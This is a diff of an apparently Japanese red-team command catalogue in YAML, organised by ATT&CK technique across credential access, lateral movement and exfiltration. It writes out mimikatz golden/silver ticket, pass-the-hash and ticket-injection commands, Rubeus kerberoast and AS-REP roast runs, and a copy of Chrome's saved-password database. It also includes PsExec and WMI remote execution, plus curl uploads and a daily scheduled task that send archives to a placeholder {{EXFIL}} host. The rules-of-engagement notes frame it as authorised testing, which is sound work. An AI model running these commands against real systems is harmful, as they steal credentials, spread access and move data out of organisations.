+        text: WinlogonのAutoAdminLogonとDefaultPassword、PuTTYセッション、VNC、SNMPコミュニティ名、スケジュールタスクの保存資格情報などに平文や弱い保護の資格情報が残る場合がある。レジストリ全体の一括検索は負荷と秘匿情報の取得範囲が大きくなるため、対象キーと用途をROEで限定し、見つけた値は転記しない。
   - phase: 13
     technique: T1552.006
     technique_name: Group Policy Preferences
     samples:
       - type: cmd
-        id: 13-11
+        id: 13-16
         label: 【高リスク】【要確認】SYSVOLのcpassword検索
         text: findstr /s /i /m "cpassword" \\{{RHOST}}\SYSVOL\*.xml
       - type: note
-        id: 13-12
+        id: 13-17
         label: 【ROE必須】GPP cpassword探索の前提
         text: グループポリシー設定（GPP）のcpasswordはSYSVOL上のXML（Groups.xml等）に保存され、既知のAES鍵で復号可能な場合がある。読み取りは許可されたDCと共有に限定し、取得したXMLは資格情報を含むため検査後に削除する。MS14-025以降は未設定が原則だが、移行環境では残存を確認する。
   - phase: 13
@@ -1061,15 +1307,19 @@ entries:
     technique_name: Credentials from Web Browsers
     samples:
       - type: note
-        id: 13-13
+        id: 13-18
         label: ブラウザ資格情報の取得手順（ROE確認）
-        text: ブラウザ保存資格情報は対象ブラウザ・プロファイル・OS権限の前提を確認し、ROEで許可された範囲で取得手順を定める。取得した複製は用途を限定して管理し、作業終了後は速やかに削除する。
+        text: ブラウザ保存資格情報は対象ブラウザ・プロファイル・OS権限の前提を確認し、ROEで許可された範囲で取得手順を定める。Chrome/EdgeのLogin DataはDPAPIやApp-Bound Encryptionで保護され、複製だけでは復号できない環境がある。取得した複製は用途を限定して管理し、作業終了後は速やかに削除する。
+      - type: cmd
+        id: 13-19
+        label: 【高リスク】Chrome保存資格情報DBを複製
+        text: cmd.exe /c copy /y "%LOCALAPPDATA%\Google\Chrome\User Data\Default\Login Data" C:\Temp\login.db
   - phase: 13
     technique: T1555.004
     technique_name: Windows Credential Manager
     samples:
       - type: cmd
-        id: 13-14
+        id: 13-20
         label: 保存済み資格情報の一覧（cmdkey）
         text: cmdkey /list
   - phase: 13
@@ -1077,7 +1327,7 @@ entries:
     technique_name: Golden Ticket
     samples:
       - type: cmd
-        id: 13-15
+        id: 13-21
         label: 【高リスク】Golden Ticket発行（置換必須）
         text: mimikatz.exe "kerberos::golden /user:administrator /domain:{{DOMAIN}} /sid:<DOMAIN_SID> /krbtgt:<KRBTGT_NTLM> /id:500 /ptt" "exit"
   - phase: 13
@@ -1085,7 +1335,7 @@ entries:
     technique_name: Silver Ticket
     samples:
       - type: cmd
-        id: 13-16
+        id: 13-22
         label: 【高リスク】Silver Ticket発行（置換必須）
         text: mimikatz.exe "kerberos::golden /user:administrator /domain:{{DOMAIN}} /sid:<DOMAIN_SID> /rc4:<SERVICE_NTLM> /target:{{RHOST}} /service:cifs /ptt" "exit"
   - phase: 13
@@ -1093,25 +1343,33 @@ entries:
     technique_name: Kerberoasting
     samples:
       - type: cmd
-        id: 13-17
+        id: 13-23
         label: 【高リスク】SPN設定アカウントの列挙
         text: powershell.exe -nop -c "Get-ADUser -LDAPFilter '(servicePrincipalName=*)' -Properties ServicePrincipalName | Select-Object Name,ServicePrincipalName"
       - type: note
-        id: 13-18
+        id: 13-24
         label: 【ROE必須】Kerberoastingの前提と検知
         text: KerberoastingはSPNを持つサービスアカウントのTGS-REPを取得し、オフラインでパスワード解析を試みる。対象DC・アカウント・解析範囲をROEで限定し、TGS要求（4769等）の急増とRC4利用が検知されることを確認する。解析結果の資格情報は保存せず、検証後はパスワード変更を推奨する。
+      - type: cmd
+        id: 13-25
+        label: 【高リスク】RubeusでKerberoast
+        text: Rubeus.exe kerberoast /outfile:C:\Temp\kerberoast.txt
   - phase: 13
     technique: T1558.004
     technique_name: AS-REP Roasting
     samples:
       - type: cmd
-        id: 13-19
+        id: 13-26
         label: 【高リスク】事前認証無効アカウントの列挙
         text: powershell.exe -nop -c "Get-ADUser -LDAPFilter '(&(objectCategory=person)(objectClass=user)(userAccountControl:1.2.840.113556.1.4.803:=4194304))' -Properties SamAccountName | Select-Object SamAccountName"
       - type: note
-        id: 13-20
+        id: 13-27
         label: 【ROE必須】AS-REP Roastingの前提と検知
         text: AS-REP Roastingは事前認証（Kerberos pre-auth）を無効にしたアカウントへAS-REQを送り、暗号化されたAS-REPをオフライン解析する。対象アカウントとDCをROEで限定し、事前認証無効の設定と4768のログを確認する。取得したハッシュは暗号化保管し、検証後は速やかに削除する。
+      - type: cmd
+        id: 13-28
+        label: 【高リスク】RubeusでAS-REP Roast
+        text: Rubeus.exe asreproast /format:hashcat /outfile:C:\Temp\asrep.txt
   - phase: 14
     technique: T1021.001
     technique_name: Remote Desktop Protocol
@@ -1120,20 +1378,24 @@ entries:
         id: 14-01
         label: RDPで接続
         text: mstsc /v:{{RHOST}}
+      - type: cmd
+        id: 14-02
+        label: 【要確認】Restricted AdminでRDP接続
+        text: mstsc.exe /restrictedAdmin /v:{{RHOST}}
   - phase: 14
     technique: T1021.002
     technique_name: SMB/Windows Admin Shares
     samples:
       - type: cmd
-        id: 14-02
+        id: 14-03
         label: IPC$へ接続
         text: net use \\{{RHOST}}\IPC$
       - type: cmd
-        id: 14-03
+        id: 14-04
         label: 管理共有C$へコピー
         text: copy /y "%TEMP%\product.exe" "\\{{RHOST}}\C$\Windows\Temp\product.exe"
       - type: cmd
-        id: 14-04
+        id: 14-05
         label: 管理共有C$の一覧
         text: dir \\{{RHOST}}\C$
   - phase: 14
@@ -1141,11 +1403,11 @@ entries:
     technique_name: Distributed Component Object Model
     samples:
       - type: note
-        id: 14-05
+        id: 14-06
         label: 【高リスク】DCOM経由のリモート実行前提
         text: DCOMによるリモート実行はRPC（135番）と動的ポート、管理者権限、DCOMの起動・アクセス許可が必要になる。MMC20.ApplicationやShellWindows等の既存オブジェクトは環境により動作が異なるため、対象OSとサービス起動状態を確認し、ROEで許可されたホストに限定して検証する。
       - type: cmd
-        id: 14-06
+        id: 14-07
         label: 【要確認】RPCエンドポイントの到達確認
         text: powershell.exe -nop -c "Test-NetConnection -ComputerName {{RHOST}} -Port 135 -InformationLevel Detailed"
   - phase: 14
@@ -1153,11 +1415,11 @@ entries:
     technique_name: SSH
     samples:
       - type: cmd
-        id: 14-07
+        id: 14-08
         label: OpenSSHでポート指定接続
         text: ssh.exe -p {{RPORT}} {{USER}}@{{RHOST}}
       - type: cmd
-        id: 14-08
+        id: 14-09
         label: SCPでリモートへファイル転送
         text: scp.exe -P {{RPORT}} C:\Temp\product.exe {{USER}}@{{RHOST}}:~/
   - phase: 14
@@ -1165,15 +1427,15 @@ entries:
     technique_name: Windows Remote Management
     samples:
       - type: cmd
-        id: 14-09
+        id: 14-10
         label: Invoke-Commandでリモート実行
         text: powershell.exe -nop -c "Invoke-Command -ComputerName {{RHOST}} -ScriptBlock { hostname }"
       - type: cmd
-        id: 14-10
+        id: 14-11
         label: Enter-PSSessionで対話接続
         text: Enter-PSSession -ComputerName {{RHOST}}
       - type: note
-        id: 14-11
+        id: 14-12
         label: 資格情報を指定したInvoke-Command
         text: 'PowerShellで対話的に資格情報を入力してリモート実行する:
 
@@ -1182,20 +1444,24 @@ entries:
           Invoke-Command -ComputerName {{RHOST}} -Credential $cred -ScriptBlock { hostname }
 
           PASSは固定マスクのため、パスワードはGet-Credentialのダイアログで入力し、スクリプトへ平文埋め込みしない。'
+      - type: cmd
+        id: 14-13
+        label: winrsでリモートコマンド実行
+        text: winrs.exe -r:{{RHOST}} cmd.exe
   - phase: 14
     technique: T1047
     technique_name: Windows Management Instrumentation
     samples:
       - type: cmd
-        id: 14-12
+        id: 14-14
         label: Invoke-CimMethodでリモート起動
         text: powershell.exe -nop -c "Invoke-CimMethod -ComputerName {{RHOST}} -ClassName Win32_Process -MethodName Create -Arguments @{CommandLine='cmd.exe /c C:\Windows\Temp\product.exe'}"
       - type: note
-        id: 14-13
+        id: 14-15
         label: Invoke-WmiMethodでリモート起動
         text: '旧来のWMI（DCOM）経由でリモートプロセスを起動する。Windows PowerShell 5.1での例: Invoke-WmiMethod -ComputerName {{RHOST}} -Class Win32_Process -Name Create -ArgumentList ''cmd.exe /c C:\Windows\Temp\product.exe''。CIM/WinRMが使える環境ではInvoke-CimMethodを優先する。'
       - type: note
-        id: 14-14
+        id: 14-16
         label: リモートWMIの前提と確認
         text: リモートWMIには管理者権限、RPC/DCOM（135番）またはWinRM（5985/5986番）の疎通、ファイアウォール設定が必要。実行後はプロセス起動とWMI-Activityログを確認する。
   - phase: 14
@@ -1203,13 +1469,13 @@ entries:
     technique_name: Pass the Hash
     samples:
       - type: note
-        id: 14-15
+        id: 14-17
         label: 【高リスク】Pass the Hash（置換必須）
         text: '標準PsExecの-pは平文パスワード用でNTLMハッシュを直接渡せない。Windowsではmimikatzのsekurlsa::pthで認証トークンを注入し、起動した新しいコマンドプロンプトでPsExecを実行する:
 
           mimikatz.exe "sekurlsa::pth /user:administrator /domain:{{DOMAIN}} /ntlm:<NTLM_HASH> /run:cmd.exe" "exit"
 
-          （新しいcmd.exeのウィンドウで）psexec.exe \\{{RHOST}} cmd.exe
+          （新しいcmd.exeのウィンドウで）psexec.exe -accepteula \\{{RHOST}} cmd.exe
 
           <NTLM_HASH>は実際の値へ置換が必要。資格情報の取扱いはROEに従い、検証後はログオンセッションを終了する。'
   - phase: 14
@@ -1217,11 +1483,11 @@ entries:
     technique_name: Pass the Ticket
     samples:
       - type: cmd
-        id: 14-16
+        id: 14-18
         label: 【高リスク】mimikatzでチケット注入
         text: mimikatz.exe "kerberos::ptt C:\Temp\ticket.kirbi"
       - type: note
-        id: 14-17
+        id: 14-19
         label: 【ROE必須】Pass the Ticketの前提と検知
         text: Pass the Ticketは窃取・発行したKerberosチケット（TGT/TGS）を現在のログオンセッションへ注入して別ホストへ認証する。チケットの入手経路と対象サービスをROEで限定し、4624のログオン種別やチケット利用時刻を確認する。注入したチケットは検証後に破棄し、必要に応じてパスワード変更を推奨する。
   - phase: 14
@@ -1229,15 +1495,15 @@ entries:
     technique_name: Service Execution
     samples:
       - type: cmd
-        id: 14-18
-        label: 【高リスク】PsExecでリモートコマンド実行
-        text: psexec.exe \\{{RHOST}} cmd.exe
-      - type: cmd
-        id: 14-19
-        label: 【高リスク】PsExecでSYSTEM実行
-        text: psexec.exe \\{{RHOST}} -s cmd.exe
-      - type: note
         id: 14-20
+        label: 【高リスク】PsExecでリモートコマンド実行
+        text: psexec.exe -accepteula \\{{RHOST}} cmd.exe
+      - type: cmd
+        id: 14-21
+        label: 【高リスク】PsExecでSYSTEM実行
+        text: psexec.exe -accepteula \\{{RHOST}} -s cmd.exe
+      - type: note
+        id: 14-22
         label: 【高リスク】sc.exeでリモートサービス作成
         text: 'リモートでサービスを作成・開始し、出力を確認後に削除する:
 
@@ -1249,7 +1515,7 @@ entries:
 
           管理者権限とリモートRPCの疎通が必要。検証後は必ずサービスを削除する。'
       - type: note
-        id: 14-21
+        id: 14-23
         label: 【高リスク】CS psexec/psexec_psh
         text: Cobalt Strikeのpsexec/psexec_pshはサービス経由でBeaconを昇格実行する。psexecは既存管理共有とサービス作成、psexec_pshはサービス実行用のペイロードを生成する。SYSTEM実行となるためROEと検証後のサービス削除を確認する。
   - phase: 14
@@ -1257,11 +1523,11 @@ entries:
     technique_name: Lateral Tool Transfer
     samples:
       - type: cmd
-        id: 14-22
+        id: 14-24
         label: 管理共有からツールを取得
         text: copy /y "\\{{RHOST}}\C$\Windows\Temp\tool.exe" "%TEMP%\tool.exe"
       - type: cmd
-        id: 14-23
+        id: 14-25
         label: robocopyでツールを取得
         text: robocopy.exe \\{{RHOST}}\C$\Windows\Temp %TEMP% tool.exe /R:1 /W:1
   - phase: 15
@@ -1345,11 +1611,23 @@ entries:
         label: tar.exeでアーカイブ作成
         text: tar.exe -a -cf C:\Temp\out.zip C:\Temp\data
   - phase: 16
+    technique: T1029
+    technique_name: Scheduled Transfer
+    samples:
+      - type: cmd
+        id: 16-01
+        label: 【高リスク】定期実行で成果物を転送
+        text: schtasks.exe /create /tn ProductExfil /tr "curl.exe -sS -T C:\Temp\out.zip https://{{EXFIL}}/upload" /sc daily /st 02:00 /f
+      - type: note
+        id: 16-02
+        label: 【ROE必須】スケジュール転送の前提
+        text: スケジュールされた転送はデータ持ち出しを自動化し、実行時刻・送信先・対象データを事前にROEで承認する。検証ではダミーデータと許可された送信先のみを使い、タスク作成後に schtasks /query /tn ProductExfil で登録を確認し、終了後は schtasks /delete /tn ProductExfil /f で削除する。
+  - phase: 16
     technique: T1041
     technique_name: Exfiltration Over C2 Channel
     samples:
       - type: artifact
-        id: 16-01
+        id: 16-03
         label: C2チャネル経由で持ち出し
         text: 確立済みのC2チャネル（HTTP/HTTPS等）に成果物を添付・分割して送信し、ダミーデータで経路と検知を確認する。実データは送らず、送信先・サイズ・ログを記録する。
   - phase: 16
@@ -1357,11 +1635,11 @@ entries:
     technique_name: Exfiltration Over Alternative Protocol
     samples:
       - type: cmd
-        id: 16-02
+        id: 16-04
         label: 【高リスク】SMB共有へ外部転送
         text: copy /y C:\Temp\out.zip \\{{EXFIL}}\share\out.zip
       - type: cmd
-        id: 16-03
+        id: 16-05
         label: 【高リスク】HTTP POSTで外部送信
         text: curl.exe -F "file=@C:\Temp\out.zip" http://{{EXFIL}}:{{LPORT}}/upload
   - phase: 16
@@ -1369,11 +1647,11 @@ entries:
     technique_name: Transfer Data to Cloud Account
     samples:
       - type: cmd
-        id: 16-04
+        id: 16-06
         label: 【要確認】rcloneでクラウドへ転送確認
         text: rclone.exe copy C:\Temp\staging remote:exfil --dry-run
       - type: note
-        id: 16-05
+        id: 16-07
         label: 【高リスク】クラウドアカウントへのデータ転送
         text: OneDrive/SharePoint、Google Drive、Dropbox、S3等のクラウドアカウントへデータを転送する際は、組織のテナントと許可された保存先を確認する。認証トークンは実値を記載せず、ダミーデータで転送経路とDLP・監査ログを確認する。検証後はアップロードしたファイルと共有リンクを削除する。
   - phase: 16
@@ -1381,11 +1659,11 @@ entries:
     technique_name: Exfiltration Over Web Service
     samples:
       - type: cmd
-        id: 16-06
+        id: 16-08
         label: 【高リスク】HTTPS PUTで成果物送信
         text: curl.exe -sS -T C:\Temp\out.zip https://{{EXFIL}}/upload
       - type: note
-        id: 16-07
+        id: 16-09
         label: 【ROE必須】Webサービス経由の持ち出し
         text: Webhook、ペースト、クラウドストレージ、メッセージングAPI等のWebサービス経由の持ち出しは、送信先とデータ種別をROEで承認する。実データは送らずダミーファイルで検証し、URL・送信時刻・サイズ・応答コードを記録する。検証後は送信先の成果物を削除し、DLPの検知を確認する。
   - phase: 17
